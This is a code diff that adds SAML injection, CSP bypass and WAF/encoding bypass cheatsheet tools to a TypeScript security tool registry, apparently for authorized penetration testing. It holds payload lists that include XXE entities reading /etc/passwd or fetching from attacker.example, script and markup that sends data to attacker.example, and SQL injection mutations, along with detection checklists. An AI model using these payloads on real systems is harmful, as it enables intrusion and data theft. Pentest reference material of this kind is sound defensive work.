+                        'Check scope escalation and consent screens',
+                        'Test with two accounts and a second client',
+                    ],
+                },
+            };
+
+            const categoryLabels: Record<string, string> = {
+                all: 'All Categories',
+                redirect: 'Redirect URI',
+                state: 'State / CSRF',
+                token: 'Token Leakage',
+                grant: 'Grant Type Abuse',
+                oidc: 'OIDC / JWT',
+                detection: 'Detection',
+            };
+
+            const selected: CheatsheetSection[] = category === 'all'
+                ? Object.values(sections)
+                : [sections[category]].filter((section): section is CheatsheetSection => Boolean(section));
+
+            return cheatsheetResult('OAuth / OIDC Cheatsheet', selected, {
+                context: [{ label: 'Category', value: categoryLabels[category] ?? category }],
+            });
+        }, { label: 'OAuth / OIDC' }),
+    },
+
+    // =================SAML INJECTION=================
+    {
+        execution: 'worker',
+        manualByDefault: true,
+        id: 'saml-injection-cheatsheet',
+        name: 'SAML Injection Cheatsheet',
+        description: 'SAML signature wrapping, XXE, assertion manipulation and replay checks (for authorized testing)',
+        category: 'security',
+        keywords: ['saml', 'sso', 'assertion', 'signature', 'xsw', 'xxe', 'payload'],
+        informational: true,
+        recipeCompatible: false,
+        inputs: [
+            {
+                name: 'category',
+                type: 'select',
+                label: 'Category',
+                defaultValue: 'all',
+                options: [
+                    { label: 'All Categories', value: 'all' },
+                    { label: 'XML Signature Wrapping', value: 'xsw' },
+                    { label: 'XXE', value: 'xxe' },
+                    { label: 'Assertion Manipulation', value: 'assertion' },
+                    { label: 'Replay', value: 'replay' },
+                    { label: 'Detection', value: 'detection' },
+                ],
+            },
+        ],
+        execute: async (inputs) => wrapTool(() => {
+            const category = S(inputs.category, 'all');
+
+            const sections: Record<string, CheatsheetSection> = {
+                xsw: {
+                    title: 'XML Signature Wrapping',
+                    items: [
+                        'Move the signed Assertion into an unsigned Assertion',
+                        'Duplicate the Assertion ID and reference the signed copy',
+                        'Wrap the signed Response inside a new Response',
+                        'Change the Reference URI to a different Assertion ID',
+                        'Add a second Assertion after the signed one',
+                        'Use a comment to split the NameID',
+                        'Change the Signature position in the document',
+                        'Exploit a permissive XML parser with namespace confusion',
+                    ],
+                },
+                xxe: {
+                    title: 'XML External Entity',
+                    items: [
+                        '<!DOCTYPE saml:Assertion [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>',
+                        '<!DOCTYPE saml:Assertion [<!ENTITY xxe SYSTEM "http://attacker.example/">]>',
+                        '<!DOCTYPE saml:Assertion [<!ENTITY % xxe SYSTEM "http://attacker.example/dtd"> %xxe;]>',
+                        'Use a parameter entity in the DOCTYPE',
+                        'Use an external DTD with a nested entity',
+                        'Test blind XXE with an out-of-band listener',
+                    ],
+                },
+                assertion: {
+                    title: 'Assertion Manipulation',
+                    items: [
+                        'Change NameID to admin@example.com',
+                        'Change an AttributeValue to role=admin',
+                        'Remove the Conditions element',
+                        'Extend NotOnOrAfter',
+                        'Change Audience to a different SP',
+                        'Change Recipient or Destination',
+                        'Remove InResponseTo',
+                        'Remove the signature and re-sign with a self-signed key',
+                        'Use an unsigned Assertion if the SP accepts it',
+                        'Comment injection: admin<!---->@example.com',
+                    ],
+                },
+                replay: {
+                    title: 'Replay',
+                    items: [
+                        'Reuse a valid SAMLResponse',
+                        'Replay after logout',
+                        'Replay against a second SP',
+                        'Use a response with a long NotOnOrAfter',
+                        'Reuse the same assertion ID',
+                        'Race the SP with two parallel submissions',
+                    ],
+                },
+                detection: {
+                    title: 'Detection & Checklist',
+                    items: [
+                        'Decode SAMLResponse from base64 and inflate it',
+                        'Check whether the signature covers the whole Response or only the Assertion',
+                        'Check whether unsigned assertions are accepted',
+                        'Check audience, recipient, destination and InResponseTo',
+                        'Check NotBefore and NotOnOrAfter',
+                        'Check replay protection and assertion ID caching',
+                        'Check XML parser DTD and external entity settings',
+                        'Use SAML Raider in Burp Suite',
+                    ],
+                },
+            };
+
+            const categoryLabels: Record<string, string> = {
+                all: 'All Categories',
+                xsw: 'XML Signature Wrapping',
+                xxe: 'XXE',
+                assertion: 'Assertion Manipulation',
+                replay: 'Replay',
+                detection: 'Detection',
+            };
+
+            const selected: CheatsheetSection[] = category === 'all'
+                ? Object.values(sections)
+                : [sections[category]].filter((section): section is CheatsheetSection => Boolean(section));
+
+            return cheatsheetResult('SAML Injection Cheatsheet', selected, {
+                context: [{ label: 'Category', value: categoryLabels[category] ?? category }],
+            });
+        }, { label: 'SAML Injection' }),
+    },
+
+    // =================CSP BYPASS=================
+    {
+        execution: 'worker',
+        manualByDefault: true,
+        id: 'csp-bypass-cheatsheet',
+        name: 'CSP Bypass Cheatsheet',
+        description: 'Content Security Policy bypass payloads and policy review checks (for authorized testing)',
+        category: 'security',
+        keywords: ['csp', 'content-security-policy', 'bypass', 'nonce', 'jsonp', 'xss', 'payload'],
+        informational: true,
+        recipeCompatible: false,
+        inputs: [
+            {
+                name: 'category',
+                type: 'select',
+                label: 'Category',
+                defaultValue: 'all',
+                options: [
+                    { label: 'All Categories', value: 'all' },
+                    { label: 'Allowlist Bypass', value: 'allowlist' },
+                    { label: 'JSONP / CDN', value: 'jsonp' },
+                    { label: 'Nonce / Hash', value: 'nonce' },
+                    { label: 'strict-dynamic', value: 'strict' },
+                    { label: 'Base / Dangling Markup', value: 'dangling' },
+                    { label: 'Detection', value: 'detection' },
+                ],
+            },
+        ],
+        execute: async (inputs) => wrapTool(() => {
+            const category = S(inputs.category, 'all');
+
+            const sections: Record<string, CheatsheetSection> = {
+                allowlist: {
+                    title: 'Allowlist Bypass',
+                    items: [
+                        "script-src 'self'",
+                        "script-src 'self' https://cdn.example",
+                        'script-src *',
+                        'script-src data:',
+                        'script-src blob:',
+                        "script-src 'unsafe-inline'",
+                        "script-src 'unsafe-eval'",
+                        'script-src http:',
+                        'object-src *',
+                        'base-uri *',
+                    ],
+                },
+                jsonp: {
+                    title: 'JSONP / CDN',
+                    items: [
+                        '<script src="/api/jsonp?callback=alert(1)//"></script>',
+                        '<script src="https://cdn.example/jsonp?callback=alert(1)//"></script>',
+                        "<script src=\"https://cdn.example/angular.min.js\"></script><div ng-app>{{constructor.constructor('alert(1)')()}}</div>",
+                        'AngularJS expression injection on an allowlisted CDN',
+                        'JSONP endpoint on an allowlisted domain',
+                        'User-uploaded JavaScript on an allowlisted CDN',
+                        'Open redirect on an allowlisted domain to a script',
+                        '<script src="https://allowlisted.example/redirect?url=https://attacker.example/x.js"></script>',
+                    ],
+                },
+                nonce: {
+                    title: 'Nonce / Hash',
+                    items: [
+                        "script-src 'nonce-abc123'",
+                        'Reuse a nonce across responses',
+                        'Predictable nonce',
+                        'Nonce reflected in the page',
+                        'Nonce in a cached response',
+                        "style-src 'nonce-abc123' with CSS injection",
+                    ],
+                },
+                strict: {
+                    title: 'strict-dynamic',
+                    items: [
+                        "script-src 'strict-dynamic'",
+                        "script-src 'strict-dynamic' 'nonce-abc123'",
+                        'Inject a script through an allowlisted gadget',
+                        'Use a trusted script to create a new script element',
+                        'DOM clobbering to bypass strict-dynamic',
+                        'Trusted Types not enforced',
+                    ],
+                },
+                dangling: {
+                    title: 'Base / Dangling Markup',
+                    items: [
+                        '<base href="https://attacker.example/">',
+                        '<a href="https://attacker.example/?',
+                        '<form action="https://attacker.example/">',
+                        '<meta http-equiv="refresh" content="0;url=https://attacker.example/">',
+                        'CSS injection with background-image:url(https://attacker.example/)',
+                        'Dangling markup to exfiltrate a CSRF token',
+                    ],
+                },
+                detection: {
+                    title: 'Detection & Checklist',
+                    items: [
+                        'Parse the Content-Security-Policy header',
+                        "Check for 'unsafe-inline', 'unsafe-eval', * and data:",
+                        'Check object-src, base-uri, form-action and frame-ancestors',
+                        'Check nonce and hash generation',
+                        'Check allowlisted domains for JSONP and user content',
+                        'Use Google CSP Evaluator',
+                        'Test with a harmless alert and a report-only policy',
+                    ],
+                },
+            };
+
+            const categoryLabels: Record<string, string> = {
+                all: 'All Categories',
+                allowlist: 'Allowlist Bypass',
+                jsonp: 'JSONP / CDN',
+                nonce: 'Nonce / Hash',
+                strict: 'strict-dynamic',
+                dangling: 'Base / Dangling Markup',
+                detection: 'Detection',
+            };
+
+            const selected: CheatsheetSection[] = category === 'all'
+                ? Object.values(sections)
+                : [sections[category]].filter((section): section is CheatsheetSection => Boolean(section));
+
+            return cheatsheetResult('CSP Bypass Cheatsheet', selected, {
+                context: [{ label: 'Category', value: categoryLabels[category] ?? category }],
+            });
+        }, { label: 'CSP Bypass' }),
+    },
+
+    // =================WAF / ENCODING BYPASS=================
+    {
+        execution: 'worker',
+        manualByDefault: true,
+        id: 'waf-bypass-cheatsheet',
+        name: 'WAF / Encoding Bypass Cheatsheet',
+        description: 'WAF fingerprinting, encoding and parser-confusion bypass mutations (for authorized testing)',
+        category: 'security',
+        keywords: ['waf', 'bypass', 'encoding', 'obfuscation', 'filter', 'payload'],
+        informational: true,
+        recipeCompatible: false,
+        inputs: [
+            {
+                name: 'category',
+                type: 'select',
+                label: 'Category',
+                defaultValue: 'all',
+                options: [
+                    { label: 'All Categories', value: 'all' },
+                    { label: 'Encoding', value: 'encoding' },
+                    { label: 'Case & Whitespace', value: 'case' },
+                    { label: 'Comments & Separators', value: 'comments' },
+                    { label: 'Keyword Obfuscation', value: 'keywords' },
+                    { label: 'Protocol / Parser', value: 'parser' },
+                    { label: 'Detection', value: 'detection' },
+                ],
+            },
+        ],
+        execute: async (inputs) => wrapTool(() => {
+            const category = S(inputs.category, 'all');
+
+            const sections: Record<string, CheatsheetSection> = {
+                encoding: {
+                    title: 'Encoding',
+                    items: [
+                        '%27%20OR%201=1--',
+                        '%2527%2520OR%25201=1--',
+                        '%u0027%u0020OR%u00201=1--',
+                        '\\u0027 OR 1=1--',
+                        '&#39; OR 1=1--',
+                        '&apos; OR 1=1--',
+                        '0x27204f5220313d312d2d',
+                        'JTIgT1IgMT0xLS0=',
+                        '%c0%a7 OR 1=1--',
+                        '%e0%80%a7 OR 1=1--',
+                        '%ef%bc%87 OR 1=1--',
+                        '%uFF07 OR 1=1--',
+                    ],
+                },
+                case: {
+                    title: 'Case & Whitespace',
+                    items: [
+                        'SeLeCt',
+                        'UNION SELECT',
+                        'union/**/select',
+                        'union%09select',
+                        'union%0aselect',
+                        'union%0dselect',
+                        'union+select',
+                        'union%20select',
+                        'union%00select',
+                        '`union` `select`',
+                    ],
+                },
+                comments: {
+                    title: 'Comments & Separators',
+                    items: [
+                        '/*!50000SELECT*/',
+                        '/*!UNION*/',
+                        'UN/**/ION',
+                        'SEL/**/ECT',
+                        '-- comment',
+                        '# comment',
+                        ';--',
+                        '||',
+                        '&&',
+                        '/*!50000UNION*//*!50000SELECT*/',
+                    ],
+                },
+                keywords: {
+                    title: 'Keyword Obfuscation',
+                    items: [
+                        'CONCAT(0x41,0x42)',
+                        'CHAR(65,66)',
+                        '0x41424344',
+                        'UNHEX(41424344)',
+                        'CONCAT_WS(0x2c,user(),database())',
+                        'GROUP_CONCAT(table_name)',
+                        'INFORMATION_SCHEMA.TABLES',
+                        'substring(database(),1,1)',
+                        'ascii(substring(user(),1,1))',
+                        'CASE WHEN 1=1 THEN 1 ELSE 0 END',
+                    ],
+                },
+                parser: {
+                    title: 'Protocol / Parser',
+                    items: [
+                        'Transfer-Encoding: chunked with a chunked body',
+                        'Content-Type: application/x-www-form-urlencoded with JSON',
+                        'Content-Type: multipart/form-data with a JSON part',
+                        'HTTP parameter pollution: id=1&id=2',
+                        'Path normalization: /admin/../admin',
+                        'X-Original-URL: /admin',
+                        'X-Rewrite-URL: /admin',
+                        'HTTP/2 with a downgrade to HTTP/1.1',
+                        'Duplicate Content-Length headers',
+                        'Unicode normalization of a keyword',
+                    ],
+                },
+                detection: {
+                    title: 'Detection & Checklist',
+                    items: [
+                        'Identify the WAF from headers and block pages',
+                        'Compare baseline and bypass responses',
+                        'Check status codes, body length and timing',
+                        'Test one mutation at a time',
+                        'Check rate limiting and IP blocking',
+                        'Use wafw00f for fingerprinting',
+                        'Use sqlmap --tamper for SQLi mutations',
+                        'Keep requests within the authorized scope',
+                    ],
+                },
+            };
+
+            const categoryLabels: Record<string, string> = {
+                all: 'All Categories',
+                encoding: 'Encoding',
+                case: 'Case & Whitespace',
+                comments: 'Comments & Separators',
+                keywords: 'Keyword Obfuscation',
+                parser: 'Protocol / Parser',
+                detection: 'Detection',
+            };
+
+            const selected: CheatsheetSection[] = category === 'all'
+                ? Object.values(sections)
+                : [sections[category]].filter((section): section is CheatsheetSection => Boolean(section));
+
+            return cheatsheetResult('WAF / Encoding Bypass Cheatsheet', selected, {
+                context: [{ label: 'Category', value: categoryLabels[category] ?? category }],
+            });
+        }, { label: 'WAF / Encoding Bypass' }),
+    },
 ];
